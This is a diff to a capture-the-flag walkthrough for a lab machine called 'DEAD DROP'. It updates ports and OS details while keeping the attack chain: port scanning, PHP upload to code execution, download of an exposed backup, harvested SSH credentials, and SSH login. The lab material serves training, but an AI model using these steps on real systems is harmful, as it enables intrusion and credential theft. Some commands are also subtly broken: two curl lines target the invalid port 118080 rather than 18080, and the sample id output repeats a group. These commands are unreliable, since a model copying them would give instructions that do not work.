@@ -8,7 +8,7 @@
 ## Challenge Summary
 
 - **Machine Name**: DEAD DROP
-- **Target OS**: Debian 12 (Linux)
+- **Target OS**: Alpine Linux 3.24.4 (x86_64), OpenRC init
 - **Difficulty**: Easy
 - **Intended Attack Chain**:
   1. Service and network port discovery.
@@ -16,7 +16,7 @@
   3. Identification of an unrestricted PHP file upload vulnerability.
   4. Discovery and extraction of an exposed backup archive.
   5. Operator credential harvesting (`d.miller`).
-  6. SSH access on port 2222.
+  6. SSH access on port 22.
   7. Enumeration of `sudo` privileges.
   8. Identification of a root-executed script sourcing a user-writable configuration file.
   9. Privilege escalation to root.
@@ -28,11 +28,15 @@
 
 ## Attack Machine & Target Setup
 
-In the default Docker Compose configuration, the target services are mapped to local loopback interfaces on the attacker/host machine:
+The VM exposes HTTP (port 80) and SSH (port 22) on its guest network interface.
+When accessed via QEMU user-mode networking or VirtualBox NAT with host port
+forwarding, use the forwarded host ports (e.g. 18080 → 80, 12222 → 22). When
+on the same lab network (Host-Only / Internal Network), use the VM's DHCP
+address directly on ports 80 and 22.
 
-- **Target Host**: `127.0.0.1`
-- **Target HTTP Port**: `8080` (maps to internal port 80)
-- **Target SSH Port**: `2222` (maps to internal port 22)
+- **Target Host**: the VM's IP (DHCP) or `127.0.0.1` when using port forwarding
+- **Target HTTP Port**: `80` (guest), forwarded host port (e.g. `18080`)
+- **Target SSH Port**: `22` (guest), forwarded host port (e.g. `12222`)
 
 ---
 
@@ -44,23 +48,23 @@ From the **attacker host**, scan the open TCP ports using `nmap`:
 
 ```bash
 # Executed on ATTACKER HOST
-nmap -sV -sC -p 8080,2222 127.0.0.1
+nmap -sV -sC -p 80,22 <TARGET>
 ```
 
 **Expected Scan Output**:
 ```text
 PORT     STATE SERVICE VERSION
-2222/tcp open  ssh     OpenSSH 9.2p1 Debian 2+deb12u3 (protocol 2.0)
-| ssh-hostkey: 
+22/tcp   open  ssh     OpenSSH (Alpine Linux)
+| ssh-hostkey:
 |   ...
-8080/tcp open  http    nginx 1.22.1
-|_http-server-header: nginx/1.22.1
+80/tcp   open  http    nginx
+|_http-server-header: nginx
 |_http-title: BlackVault File Exchange | Internal Gateway
 ```
 
 **What the player observes**:
-- Port `8080` is running an **Nginx 1.22.1** HTTP server.
-- Port `2222` is hosting an **OpenSSH 9.2** daemon.
+- Port `80` is running an **Nginx** HTTP server.
+- Port `22` is hosting an **OpenSSH** daemon.
 
 ---
 
@@ -72,7 +76,7 @@ Examine the HTTP response headers returned by the web server:
 
 ```bash
 # Executed on ATTACKER HOST
-curl -sI http://127.0.0.1:8080/
+curl -sI http://127.0.0.1:118080/
 ```
 
 **Expected Output**:
@@ -98,7 +102,7 @@ Retrieve and inspect the HTML source of the main landing page (`index.php`):
 
 ```bash
 # Executed on ATTACKER HOST
-curl -s http://127.0.0.1:8080/ | grep -E -A 5 -B 2 "(<!--|backups|d\.miller)"
+curl -s http://127.0.0.1:118080/ | grep -E -A 5 -B 2 "(<!--|backups|d\.miller)"
 ```
 
 **Expected Findings**:
@@ -131,7 +135,7 @@ curl -s http://127.0.0.1:8080/ | grep -E -A 5 -B 2 "(<!--|backups|d\.miller)"
 
 ### 3.1 Analyzing the Dropzone (`/upload.php`)
 
-Browsing to `http://127.0.0.1:8080/upload.php` reveals the **Corporate Payload Dropzone**. The interface states:
+Browsing to `http://127.0.0.1:18080/upload.php` reveals the **Corporate Payload Dropzone**. The interface states:
 - Files are saved directly to `/uploads/`.
 - Ingestion mode is operating in **Legacy Standalone Mode**, with automated payload sanitization offline.
 
@@ -187,24 +191,24 @@ Upload the payload using `curl`:
 
 ```bash
 # Executed on ATTACKER HOST
-curl -s -F "file=@test_exec.php" http://127.0.0.1:8080/upload.php | grep -i "Transfer Completed"
+curl -s -F "file=@test_exec.php" http://127.0.0.1:18080/upload.php | grep -i "Transfer Completed"
 ```
 
 Request the uploaded file through Nginx:
 
 ```bash
 # Executed on ATTACKER HOST
-curl -s http://127.0.0.1:8080/uploads/test_exec.php
+curl -s http://127.0.0.1:18080/uploads/test_exec.php
 ```
 
 **Expected Output**:
 ```text
 EXEC_TEST_OK
-Current User: www-data
-ID: uid=33(www-data) gid=33(www-data) groups=33(www-data)
+Current User: nginx
+ID: uid=101(nginx) gid=102(nginx) groups=82(www-data),102(nginx),102(nginx)
 ```
 
-**Takeaway**: The tester has established arbitrary PHP execution in the context of the unprivileged web service account (`www-data`).
+**Takeaway**: The tester has established arbitrary PHP execution in the context of the unprivileged web service account (`nginx` on Alpine).
 
 ---
 
@@ -218,7 +222,7 @@ In `config/nginx.conf`, the `/backups/` block has `autoindex on`:
 
 ```bash
 # Executed on ATTACKER HOST
-curl -s http://127.0.0.1:8080/backups/
+curl -s http://127.0.0.1:18080/backups/
 ```
 
 **Expected Output**: An HTML directory listing showing `bv-backup-20240314.tar.gz`.
@@ -229,7 +233,7 @@ Download the archive from the server:
 
 ```bash
 # Executed on ATTACKER HOST
-curl -s -O http://127.0.0.1:8080/backups/bv-backup-20240314.tar.gz
+curl -s -O http://127.0.0.1:18080/backups/bv-backup-20240314.tar.gz
 ```
 
 List the contents of the compressed archive without extracting:
@@ -281,7 +285,7 @@ Notes:
 **Harvested Credentials**:
 - **Username**: `d.miller`
 - **Password**: `V@ult2024!Secure`
-- **Target Service**: OpenSSH (Port 22 internally, mapped to port 2222 on host)
+- **Target Service**: OpenSSH (Port 22 internally, mapped to port 12222 on host)
 
 ---
 
@@ -289,11 +293,11 @@ Notes:
 
 ### 5.1 Authenticating via SSH
 
-Establish an interactive terminal session over port 2222:
+Establish an interactive terminal session over port 12222:
 
 ```bash
 # Executed on ATTACKER HOST
-ssh -p 2222 d.miller@127.0.0.1
+ssh -p 12222 d.miller@127.0.0.1
 ```
 
 When prompted for password, enter:
@@ -302,7 +306,7 @@ When prompted for password, enter:
 Upon successful authentication, a bash prompt is presented:
 
 ```text
-d.miller@dead-drop:~$
+d.miller@localhost:~$
 ```
 
 ### 5.2 Retrieving the User Flag
